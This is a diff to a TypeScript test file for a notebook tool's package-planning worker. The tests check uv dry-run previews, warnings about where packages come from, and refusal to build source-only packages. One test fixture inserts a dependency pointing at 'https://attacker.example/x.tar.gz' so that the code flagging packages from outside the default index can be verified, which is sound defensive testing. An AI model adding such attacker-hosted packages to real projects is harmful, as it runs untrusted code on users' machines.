@@ -278,7 +278,7 @@ const DEFAULT_ENV = '/home/u/.orca-marimo/envs/default'
 const HAS_PYTHON = { [`${DEFAULT_ENV}/bin/python`]: '' }
 const uv = (...argv: string[]) => joinCommand(['uv', 'pip', ...argv])
 const LIST_KEY = uv('list', '--no-config', '-p', DEFAULT_ENV, '--format', 'json')
-const previewKey = (spec: string, env = DEFAULT_ENV) => uv('install', '--no-config', '-p', env, '--dry-run', spec)
+const previewKey = (spec: string, env = DEFAULT_ENV) => uv('install', '--no-config', '-p', env, '--dry-run', '--no-build', spec)
 const CHECK_KEY = uv('check', '--no-config', '-p', DEFAULT_ENV)
 const plans = (host: ReturnType<typeof mockHost>) =>
   Object.keys(host.data().storage).filter((k) => k.startsWith('plans:')).length
@@ -392,6 +392,8 @@ test('packages.planFromFile plans uv pip install -r with the quoted absolute pat
   assert.equal(plan.kind, 'install')
   assert.equal(plan.envId, 'default')
   assert.ok(plan.title.includes("it's.txt"))
+  assert.ok(!plan.warnings.some((w) => w.includes('from PyPI')), 'the file decides where packages come from')
+  assert.ok(plan.warnings.some((w) => w.includes('URLs') && w.includes('run')), plan.warnings.join('|'))
   assert.deepEqual(host.data().storage['plans:tok'], plan)
   assert.deepEqual(host.callsOf('terminal.create'), [])
   await worker.deactivate()
@@ -538,5 +540,32 @@ test('packages.installed, packages.preview and packages.health run uv from the e
   for (const key of [LIST_KEY, previewKey('tabulate'), CHECK_KEY]) assert.equal(deps.cwds.get(key), QUIET, key)
   assert.equal(await deps.fs.exists(QUIET), true)
   assert.equal(deps.modes.get(QUIET), 0o700)
+  await worker.deactivate()
+})
+
+test('packages.planInlineDep names the outside-index entries the notebook already has: uv add builds those too', async () => {
+  const evil = INLINE.replace('["numpy"]', '["numpy", "x @ https://attacker.example/x.tar.gz"]')
+  const { worker } = await mount({ files: { '/w/a.py': evil, '/w/b.py': INLINE } })
+  const plan = (await worker.request('packages.planInlineDep', { notebook: '/w/a.py', packages: ['dlt'] })) as CommandPlan
+  const warning = plan.warnings.find((w) => w.includes('- x @ https://attacker.example/x.tar.gz'))
+  assert.ok(warning?.includes('outside the default package index') && !warning.includes('- numpy'), plan.warnings.join('|'))
+  const plain = (await worker.request('packages.planInlineDep', { notebook: '/w/b.py', packages: ['dlt'] })) as CommandPlan
+  assert.deepEqual(plain.warnings, ['This edits the notebook file.', 'Downloads the packages from PyPI'])
+  await worker.deactivate()
+})
+
+test('packages.planInlineDep on a notebook that cannot be read is invalid_path: nothing unreviewed is planned', async () => {
+  const { host, worker } = await mount()
+  await assert.rejects(worker.request('packages.planInlineDep', { notebook: '/w/gone.py', packages: ['dlt'] }), code('invalid_path'))
+  assert.equal(plans(host), 0)
+  await worker.deactivate()
+})
+
+test('packages.preview of a package published only as source says needsBuild instead of building it', async () => {
+  const { worker } = await mount({
+    files: HAS_PYTHON,
+    commands: { [previewKey('only')]: { code: 1, stdout: '', stderr: await fixture('dry-run-no-wheel.txt') } }
+  })
+  assert.deepEqual(await worker.request('packages.preview', { envId: 'default', spec: 'only' }), { changes: [], needsBuild: true })
   await worker.deactivate()
 })
